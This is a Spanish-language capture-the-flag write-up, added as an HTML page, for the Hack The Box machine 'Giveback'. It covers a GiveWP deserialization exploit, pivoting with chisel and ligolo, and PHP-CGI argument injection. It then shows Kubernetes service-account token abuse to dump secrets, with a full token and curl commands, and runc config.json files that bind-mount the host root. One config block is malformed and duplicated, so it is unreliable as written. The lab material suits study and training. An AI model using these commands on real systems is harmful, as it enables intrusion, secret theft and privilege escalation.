@@ -1,0 +1,420 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Giveback - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Giveback, una máquina medium de Hack The Box con Pivoting, Privilege Escalation.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Giveback</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-01-03">3 de enero de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>26 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Pivoting</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/giveback/giveback.png"
+              alt="Giveback"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/01.png" alt=") nmap -p- --open --min-rate 5000 -sS -oG allports 10.10.11.94 -n -Pn -vvv" width="927" height="517" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/02.png" alt="http://10.10.11.94 200 0K Bootstrap0.3, CountryRESERVEDZZ, HTML5, HTTPServernginx" width="1919" height="190" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/03.png" alt="‘See details on GiveWP — Donation Plugin and Fundraising Platform  3.14.0 - Missing Autho" width="985" height="528" loading="lazy" decoding="async"></figure>
+          <p>Un PHP Object Injection?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/04.png" alt="deserialization of untrusted input from the ‘give _title' parameter. This makes it possibl" width="1047" height="262" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/05.png" alt="22/tcp open ssh OpenSSH 8.9p1 Ubuntu 3ubuntu@.13 (Ubuntu Linux; protocol 2.0)" width="1136" height="943" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/06.png" alt="http://10.10.11.94:30686 200 0K CountryRESERVEDZZ, IP10.10.11.94, UncommonHeaders" width="1523" height="158" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/07.png" alt=" curl http://10.10.11.94:30686" width="764" height="312" loading="lazy" decoding="async"></figure>
+          <p>Ok</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/08.png" alt="d e«  C O D http://10.10.11.94:30686" width="540" height="264" loading="lazy" decoding="async"></figure>
+          <p>El exploit nos pide una url de donación</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/09.png" alt="python CVE-2024-5932-rce.py -u URL_TO_EXPLOTT(Donation Form URL) -c COMMAND_TO_EXECUTE" width="1080" height="385" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/10.png" alt="Might as well get the portal up so we can start the process." width="1053" height="773" loading="lazy" decoding="async"></figure>
+          <p>Tenemos un dominio</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/11.png" alt="All donations directly impact our organization and help us further our mission." width="1429" height="981" loading="lazy" decoding="async"></figure>
+          <p>Aquí parece ser que se realiza una donación o algo parecido</p>
+          <p>Al parecer la vulnerabilidad es un PHP Deserialization</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/12.png" alt="Pretty  Raw  Hex" width="1561" height="400" loading="lazy" decoding="async"></figure>
+          <p>Este parece ser el endpoint</p>
+          <p>Parece que esto no nos va a llevar a nada</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/13.png" alt="2025-01-10" width="1722" height="485" loading="lazy" decoding="async"></figure>
+          <p>Si nos damos cuenta, el plugin parece tener bastantes cves con respecto a la versión que está corriendo</p>
+          <p>Vamos a ir probando cada uno</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/14.png" alt="3 give Fixedin 316.2 v" width="812" height="320" loading="lazy" decoding="async"></figure>
+          <p>Busquemos por ese CVE</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/15.png" alt="The givewp — donation plugin and fundraising platform plugin for wordpress is vulnerable t" width="793" height="284" loading="lazy" decoding="async"></figure>
+          <p>Vamos a usar ese</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/16.png" alt="remote: Total 35 (delta 10), reused 18 (delta 0), pack-reused 0 (from 0)" width="1883" height="656" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/17.png" alt=" python CVE-2024-8353.py -u http://giveback.htb/donations/the-things-we-need/ -c 'bash -c" width="1410" height="606" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/18.png" alt="/*x The name of the database for WordPress */" width="834" height="327" loading="lazy" decoding="async"></figure>
+          <p>Esas credenciales tenemos en el wp-config.php</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/19.png" alt="I have no name!@beta-vino-wp-wordpress-746fdf5c8d-wrqcn:/home$ hostname" width="787" height="145" loading="lazy" decoding="async"></figure>
+          <p>Estamos en un contenedor</p>
+          <p>En las variables de entorno hay lo siguiente</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/20.png" alt="I have no name!@beta-vino-wp-wordpress-746fdf5c8d-wrqcn:/home$ env" width="819" height="514" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/21.png" alt="WP_NGINX_SERVICE_PORT_8@_TCP=tcp://10.43.4.242:80" width="754" height="859" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/22.png" alt="BETA_VINO_WP_WORDPRESS_SERVICE_PORT_HTTPS=443" width="636" height="639" loading="lazy" decoding="async"></figure>
+          <p>La máquina no tiene ping, pero podemos comprobar si existen esos hosts y puertos abiertos de la siguiente manera</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/23.png" alt="I have no nam" width="996" height="36" loading="lazy" decoding="async"></figure>
+          <p>Si se demora, está cerrado</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/24.png" alt="I have no name!@beta-vino-wp-wordpress-746fdf5c8d-wrqcn:/home$ echo ''  /dev/tcp/10.43.61" width="1042" height="51" loading="lazy" decoding="async"></figure>
+          <p>También abierto</p>
+          <p>Vamos a copiarnos las variables de entorno para extraer todas las IP's</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/25.png" alt=" cat env  grep -of '(0-91{1,31\.){3}0-91{1,3}'  sort -u" width="691" height="240" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/26.png" alt="I have no name!@beta-vino-wp-wordpress-746fdf5c8d-wrqcn:/home$ hostname -I" width="918" height="107" loading="lazy" decoding="async"></figure>
+          <p>Nosotros tenemos esa IP</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/27.png" alt=") cat env  grep -E '(0-9{1,3}\.){3}0-9{1,3}'  sort -u" width="712" height="524" loading="lazy" decoding="async"></figure>
+          <p>Veamos qué IP's podemos alcanzar desde nuestra máquina</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/28.png" alt="I have no &lt;redacted&gt;" width="1094" height="290" loading="lazy" decoding="async"></figure>
+          <p>Todas podemos alcanzar</p>
+          <p>Ok, el que tiene abierto el puerto 5000 nos llama la atención</p>
+          <p>Vamos a usar chisel para traernos ese puerto</p>
+          <p>Como no hay python, ni wget ni curl, vamos a usar php para transferirnos el archivo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/29.png" alt="I have no name!@beta-vino-wp-wordpress-746fdf5c8d-wrqcn:/tmp$ php -a" width="778" height="605" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/30.png" alt="I have no name!@beta-vino-wp-wordpress-746fdf5c8d-wrqcn:/tmp$ ./chisel client 10.10.14.43:" width="1384" height="629" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/31.png" alt="**SRE* - This system still includes legacy CGI support. Cluster misconfiguration may likel" width="810" height="776" loading="lazy" decoding="async"></figure>
+          <p>Solo al php-cgi podemos acceder</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/32.png" alt="Captura 32." width="779" height="214" loading="lazy" decoding="async"></figure>
+          <p>Eso es curioso</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/33.png" alt="**SRE* - This system still includes legacy CGI support. Cluster misconfiguration may likel" width="926" height="120" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/34.png" alt="5 I-- Developer note: phpinfo accessible via debug mode during migration window --" width="1040" height="886" loading="lazy" decoding="async"></figure>
+          <p>Podríamos buscar por vulnerabilidades de php-cgi</p>
+          <p>Pero cómo podríamos saber la versión de php?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/35.png" alt="» curl -I http://127.0.0.1:5000/cgi-bin/php-cgi/index.php" width="708" height="238" loading="lazy" decoding="async"></figure>
+          <p>Tenemos la versión de php</p>
+          <p>Podemos ver si existe una vulnerabilidad con esa versión</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/36.png" alt="PHP CGI module may misinterpret those characters as PHP options, which may allow a malicio" width="777" height="544" loading="lazy" decoding="async"></figure>
+          <p>Entonces, para tener acceso completo, setteamos lo de ligolo</p>
+          <p>Pero hay algo a tener en cuenta</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/37.png" alt="I have no name!@beta-vino-wp-wordpress-746fdf5c8d-wrqcn:/tmp$ ./agent -connect 10.10.14.43" width="1782" height="906" loading="lazy" decoding="async"></figure>
+          <p>A pesar de tener ya todo setteado</p>
+          <p>No tenemos traza icmp</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/38.png" alt="5 packets transmitted, @ received, 100% packet loss, time 4052ms" width="806" height="411" loading="lazy" decoding="async"></figure>
+          <p>Pero si enviamos traca TCP al puerto que nos interesa</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/39.png" alt="traceroute to 10.43.2.241 (10.43.2.241), 30 hops max, 6@ byte packets" width="776" height="62" loading="lazy" decoding="async"></figure>
+          <p>Sí hay, lo que significa que sí tenemos conexión con la máquina solo que se nos está bloqueando la traza icmp</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/40.png" alt="http://10.43.2.241:5000 200 0K CountryRESERVEDZZ, HTMLS, HTTPServernginx/1.24.8, I" width="1639" height="122" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/41.png" alt="content”=$p, timeout=4; $c=stream_context_create($o); $r=gfile_get _contents(http:" width="1912" height="709" loading="lazy" decoding="async"></figure>
+          <p>Pudimos escalar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/42.png" alt="e($0); $r=afile_get contents(http://10.43.2.241:5000/cgi-bin/php-cgi?--define+allow_url_i" width="1858" height="623" loading="lazy" decoding="async"></figure>
+          <p>Ok, entonces, sí íbamos bien pero no debíamos poner etiquetas de php?</p>
+          <p>Bueno, sí, la verdad eso aún no lo entiendo pero al menos comprendí por qué ocurre la vulnerabilidad original</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/43.png" alt="Reading Orange's blog, it is clear that the bug only affects CGI mode of PHP. In this mode" width="1027" height="482" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/44.png" alt="while the second, it seems, uses something else entirely (a “soft hyphen, apparently), wit" width="994" height="738" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/45.png" alt="feel the need to escape it, and will pass it to PHP. PHP, however, will interpret it as if" width="921" height="328" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/46.png" alt="them to work with our new bug. A helpful writeup advises that, to translate our injection" width="966" height="826" loading="lazy" decoding="async"></figure>
+          <p>En todo caso, todas nos dicen que funciona inyectando código php, por lo que no sabemos por qué esta funciona sin eso, o mejor dicho, no funciona cuando mandamos código PHP</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/47.png" alt=") curl -s -X POST 'http://10.43.2.241:5000/cgi-bin/php-cgi?--define+allow_url_includes3don" width="1620" height="178" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/48.png" alt="// Legacy Windows-style PHP-CGI wrapper for Linux" width="726" height="768" loading="lazy" decoding="async"></figure>
+          <p>Bueno, por el passthru es que nos ejecuta comandos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/49.png" alt="legacy-intranet-cms-6f7bf5db84-b4z8d" width="519" height="111" loading="lazy" decoding="async"></figure>
+          <p>Estamos en otro contenedor</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/50.png" alt="&lt;redacted&gt; C28D937575603EB4ABB725861C0779DC5COAIDE4" width="1343" height="199" loading="lazy" decoding="async"></figure>
+          <p>Hay unas keys</p>
+          <p>Lo curioso es que aquí también hay kubernetes</p>
+          <p>Y recordemos que kubernetes suele tener rutas de secretos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/51.png" alt="‘mounted into pods. The default mount path for these tokens is a well-kr" width="563" height="309" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/52.png" alt="1rwxrwxrwx 1 root root 4 Jan 26 2024 /var/run - /run" width="763" height="59" loading="lazy" decoding="async"></figure>
+          <p>Vamos a run</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/53.png" alt="/tmp # cd /run" width="185" height="155" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/54.png" alt="/run/secrets # cd kubernetes.io" width="842" height="308" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/55.png" alt="&lt;redacted&gt;" width="1911" height="195" loading="lazy" decoding="async"></figure>
+          <p>Con este token podemos ver secretos puesto que en el env está el host y el puerto</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/56.png" alt="KUBERNETES_SERVICE_HOST=10.43.0.1" width="353" height="39" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/57.png" alt="KUBERNETES_PORT=tcp://10.43.0.1:443" width="415" height="51" loading="lazy" decoding="async"></figure>
+          <p>Pero y el endpoint?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/58.png" alt="/run/secrets/kubernetes.io/serviceaccount # cat namespace" width="613" height="56" loading="lazy" decoding="async"></figure>
+          <p>Nos dice que es el default</p>
+          <p>Entonces, podemos acceder de la siguiente manera</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/59.png" alt="${CACERT} --header “Authorization: Bearer ${TOKEN} -X GET ${APISERVER}/api" width="833" height="96" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/60.png" alt="You can discover all available API resources in your cluster using the kubectl api-" width="716" height="246" loading="lazy" decoding="async"></figure>
+          <p>De igual forma, así descubrimos el endpoint</p>
+          <pre data-language="bash"><code>curl -s -k -H "Authorization: Bearer eyJhbGciOiJSUzI1NiIsImtpZCI6Inp3THEyYUhkb19sV3VBcGFfdTBQa1c1S041TkNiRXpYRS11S0JqMlJYWjAifQ.eyJhdWQiOlsiaHR0cHM6Ly9rdWJlcm5ldGVzLmRlZmF1bHQuc3ZjLmNsdXN0ZXIubG9jYWwiLCJrM3MiXSwiZXhwIjoxNzk5MDc5Njk4LCJpYXQiOjE3Njc1NDM2OTgsImlzcyI6Imh0dHBzOi8va3ViZXJuZXRlcy5kZWZhdWx0LnN2Yy5jbHVzdGVyLmxvY2FsIiwianRpIjoiM2M0YTk1YTAtNzJlZi00ZWRiLTgzY2EtYjIzMDg3Y2NhOGE0Iiwia3ViZXJuZXRlcy5pbyI6eyJuYW1lc3BhY2UiOiJkZWZhdWx0Iiwibm9kZSI6eyJuYW1lIjoiZ2l2ZWJhY2suaHRiIiwidWlkIjoiMTJhOGE5Y2YtYzM1Yi00MWYzLWIzNWEtNDJjMjYyZTQzMDQ2In0sInBvZCI6eyJuYW1lIjoibGVnYWN5LWludHJhbmV0LWNtcy02ZjdiZjVkYjg0LXpjeDg4IiwidWlkIjoiNjEyYmJmZjMtOTQ3NS00ZGVmLTg2MjQtNTI1ODI4MzAwNDAzIn0sInNlcnZpY2VhY2NvdW50Ijp7Im5hbWUiOiJzZWNyZXQtcmVhZGVyLXNhIiwidWlkIjoiNzJjM2YwYTUtOWIwOC00MzhhLWEzMDctYjYwODc0NjM1YTlhIn0sIndhcm5hZnRlciI6MTc2NzU0NzMwNX0sIm5iZiI6MTc2NzU0MzY5OCwic3ViIjoic3lzdGVtOnNlcnZpY2VhY2NvdW50OmRlZmF1bHQ6c2VjcmV0LXJlYWRlci1zYSJ9.W3z3lQddph6XpqYBKcutEHhHDJrPLWibysygMdZmlb8kA5N4F4fCsBITrX8CMXSs2yhePRpf6dOLPg4XKmUleQt1GmrggBMobXfJRAVX_fo_1SmhobzNhuwrzO1_s8z5DIdLtcpWQ5FuHTZ4F2xD6z5xNmjW71lP_uX5HRUskzon7ULBiCWFkYf4OUSrXxi9Opr9WtCL-ZuH9MgRECc3m_XtKWcnt0teYTrZlwFiiWL7TefW8lxB55N5K_6oe6mEcL4w62wj7YNTXgUg08zt6QILNut7JcBE0pazTdYA34wSZOFgWZsxcBvunIAI82jMmXWzEwjz0VYJm_BRW9QKkg" https://10.43.0.1:443/api/v1/namespaces/default/secrets</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/61.png" alt="‘un/secrets/kKubernetes.1o/serviceaccount # curt -s -K -H Authorization: Bearer j(cat tok" width="1556" height="36" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/62.png" alt="aHROCHMBLY9rdwl1cm51dGVzLMR 1ZmF 1bHQuc3Z j LmNSdXNOZXTIubG9 j YWwil CIrM3MiXSwizZXhwl jox" width="1873" height="172" loading="lazy" decoding="async"></figure>
+          <p>cd /run/secrets/kubernetes.io/serviceaccount</p>
+          <pre data-language="bash"><code>curl -s --cacert ca.crt -H "Authorization: Bearer $(cat token)" https://10.43.0.1/api</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/63.png" alt="}/run/secrets/kubernetes.io/serviceaccount # curl -s --cacert ca.crt -H Authorization: Be" width="1327" height="274" loading="lazy" decoding="async"></figure>
+          <p>Es v1</p>
+          <pre data-language="bash"><code>curl -s --cacert ca.crt -H "Authorization: Bearer $(cat token)" https://10.43.0.1/api/v1</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/64.png" alt="“singularName: namespace”," width="551" height="316" loading="lazy" decoding="async"></figure>
+          <pre data-language="bash"><code>curl -s --cacert ca.crt -H "Authorization: Bearer $(cat token)" https://10.43.0.1/api/v1/namespaces/default/secrets</code></pre>
+          <p>Si grepeamos por todo lo que no sea release que eso de release suele ser un texto en base64 muy grande</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/65.png" alt="/run/secrets/kubernetes.io/serviceaccount # curl -s --cacert ca.crt -H Authorization: Bea" width="1857" height="43" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/66.png" alt="name: user-secret-babywyrm," width="481" height="77" loading="lazy" decoding="async"></figure>
+          <p>Tenemos un usuario</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/67.png" alt="mariadb-root-password: c1c1c3A@c311dHI1MzI4MjgzODNrRTRvUw==" width="731" height="123" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/68.png" alt="uid: 0349707a-9f0e-4747-921a-19122649d5c5," width="952" height="929" loading="lazy" decoding="async"></figure>
+          <p>Lo que dice masterpass es la contraseña</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/69.png" alt=" echo R1VBOUgzcmiCYld4RmtDeUxSajlvZm9YSzIZTTIDS@0=  base64 --decode" width="956" height="599" loading="lazy" decoding="async"></figure>
+          <p>Esa es la contraseña</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/70.png" alt="uid=1000(babywyrm) gid=1000(babywyrm) groups=1000(babywyrm)" width="751" height="396" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/71.png" alt="Please enter the administrative password:" width="539" height="288" loading="lazy" decoding="async"></figure>
+          <p>Nos pide una contraseña</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/72.png" alt="Error: No command specified. Use '/opt/debug --help' for usage information." width="905" height="294" loading="lazy" decoding="async"></figure>
+          <p>Ok, la contraseña es la que nos encontramos en el wp-config.php en el primer contenedor</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/73.png" alt="Error: No command specified. Use '/opt/debug --help' for usag" width="638" height="474" loading="lazy" decoding="async"></figure>
+          <p>runc/wrapper?</p>
+          <p>Vamos a investigar sobre esto</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/74.png" alt="12 jun 2025 — In this Dockerless Course lesson, Kirill Shirinkin shows how to run containe" width="780" height="402" loading="lazy" decoding="async"></figure>
+          <p>sW5sp4spa3u7RLyetrekE4oS</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/75.png" alt="babywyrm@giveback:/opt$ sudo /opt/debug --version" width="565" height="352" loading="lazy" decoding="async"></figure>
+          <p>Version 1.1.11</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/76.png" alt="Snyk Mrecently identified a flaw in runc = 1.1.11, CVE-2024-21626 2. This issue effectiv" width="1558" height="151" loading="lazy" decoding="async"></figure>
+          <p>Si nosotros ejecutamos /opt/debug spec, este nos deja un json</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/77.png" alt="babywyrm@giveback:/tmp/job$ sudo /opt/debug spec" width="772" height="346" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/78.png" alt="babywyrm@giveback:/tmp/job$ cat config.json" width="848" height="897" loading="lazy" decoding="async"></figure>
+          <p>Basándonos en ese config.json, nos creamos uno malicioso que nos realice una montura de toda la raíz</p>
+          <pre data-language="json"><code>{
+    "ociVersion": "1.0.2-dev",
+    "process": {
+        "terminal": true,
+        "user": {
+            "uid": 0,
+            "gid": 0
+        },
+        "args": [
+            "sh"
+        ],
+        "env": [
+            "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+            "TERM=xterm"
+        ],
+        "cwd": "/",
+        "rlimits": [
+            {
+                "type": "RLIMIT_NOFILE",
+                "hard": 1024,
+                "soft": 1024
+            }
+        ]
+    },
+    "root": {
+        "path": "/",
+        "readonly": false
+    },
+    "mounts": [],
+    {
+    "ociVersion": "1.0.2-dev",
+    "process": {
+        "terminal": true,
+        "user": {
+            "uid": 0,
+            "gid": 0
+        },
+        "args": [
+            "sh"
+        ],
+        "env": [
+            "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+            "TERM=xterm"
+        ],
+        "cwd": "/",
+        "rlimits": [
+            {
+                "type": "RLIMIT_NOFILE",
+                "hard": 1024,
+                "soft": 1024
+            }
+        ]
+    },
+    "root": {
+        "path": "/",
+        "readonly": false
+    },
+    "mounts": [],
+    "linux": {
+	  "resources": {
+	    "devices": [
+	      { "allow": true, "access": "rwm" }
+	    ]
+	  },
+	  "namespaces": [
+	    { "type": "mount" },
+	    { "type": "pid" },
+	    { "type": "uts" },
+	    { "type": "ipc" }
+	  ]
+	}
+}</code></pre>
+          <p>Le estamos diciendo que se nos ejecute como root y que nos de una sh al iniciarse</p>
+          <p>Ok, esto, cuando recién salió la máquina, funcionaba.</p>
+          <p>Luego la patchearon y ya no funcionaba</p>
+          <p>Pero como estamos hablando de monturas, siempre es bueno probar varias cosas</p>
+          <p>La primera, qué pasa si como montura ponemos un directorio del sistema que tiene un directorios simbólico a donde nos interesa entrar? Pues, lo probamos y sí funcionó</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/79.png" alt="Trwxrwxrwx 1 babywyrm babywyrm 13 Jan 5 00:47 root - ../../../root" width="821" height="251" loading="lazy" decoding="async"></figure>
+          <p>Tenemos dentro de /tmp/moot un directorio que apunta a /root</p>
+          <p>Ahora, en el config.json</p>
+          <pre data-language="json"><code>{
+  "ociVersion": "1.0.2",
+  "process": {
+    "terminal": false,
+    "user": { "uid": 0, "gid": 0 },
+    "args": ["sh"],
+    "env": [
+      "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    ],
+    "cwd": "/"
+  },
+  "root": {
+    "path": "rootfs",
+    "readonly": false
+  },
+  "hostname": "runc-root",
+  "mounts": [
+    { "destination": "/proc", "type": "proc", "source": "proc" },
+    {
+      "destination": "/bin",
+      "type": "bind",
+      "source": "/bin",
+      "options": ["bind", "ro"]
+    },
+    {
+      "destination": "/lib",
+      "type": "bind",
+      "source": "/lib",
+      "options": ["bind", "ro"]
+    },
+    {
+      "destination": "/lib64",
+      "type": "bind",
+      "source": "/lib64",
+      "options": ["bind", "ro"]
+    },
+    {
+      "destination": "/mnt",
+      "type": "bind",
+      "source": "/tmp/moot/root",
+      "options": ["bind", "ro"]
+    }
+  ],
+  "linux": {
+    "namespaces": [
+      { "type": "pid" },
+      { "type": "network" },
+      { "type": "uts" },
+      { "type": "ipc" },
+      { "type": "mount" }
+    ]
+  }
+}</code></pre>
+          <p>Y ejecutamos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/80.png" alt="babywyrm@giveback:/tmp/runc$ sudo /opt/debug run flag --debug" width="771" height="643" loading="lazy" decoding="async"></figure>
+          <p>La segunda (que es la que usamos), y en términos de path trasversal? Funciona?</p>
+          <p>Bueno, pues sí</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/81.png" alt="babywyrm@giveback:/tmp/runc$ sudo /opt/debug run flag --debug" width="795" height="327" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/82.png" alt="1ib64" width="494" height="853" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/giveback/83.png" alt="audit__.sh" width="420" height="261" loading="lazy" decoding="async"></figure>
+          <p>Así tenemos el config.json</p>
+          <pre data-language="json"><code>{
+  "ociVersion": "1.0.2",
+  "process": {
+    "terminal": false,
+    "user": { "uid": 0, "gid": 0 },
+    "args": ["sh"],
+    "env": [
+      "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    ],
+    "cwd": "/"
+  },
+  "root": {
+    "path": "rootfs",
+    "readonly": false
+  },
+  "hostname": "runc-root",
+  "mounts": [
+    { "destination": "/proc", "type": "proc", "source": "proc" },
+    {
+      "destination": "/bin",
+      "type": "bind",
+      "source": "/bin",
+      "options": ["bind", "ro"]
+    },
+    {
+      "destination": "/lib",
+      "type": "bind",
+      "source": "/lib",
+      "options": ["bind", "ro"]
+    },
+    {
+      "destination": "/lib64",
+      "type": "bind",
+      "source": "/lib64",
+      "options": ["bind", "ro"]
+    },
+    {
+      "destination": "/mnt",
+      "type": "bind",
+      "source": "../../../../../",
+      "options": ["bind", "ro"]
+    }
+  ],
+  "linux": {
+    "namespaces": [
+      { "type": "pid" },
+      { "type": "network" },
+      { "type": "uts" },
+      { "type": "ipc" },
+      { "type": "mount" }
+    ]
+  }
+}</code></pre>
+        </div>
+  </article>
+</body>
+</html>
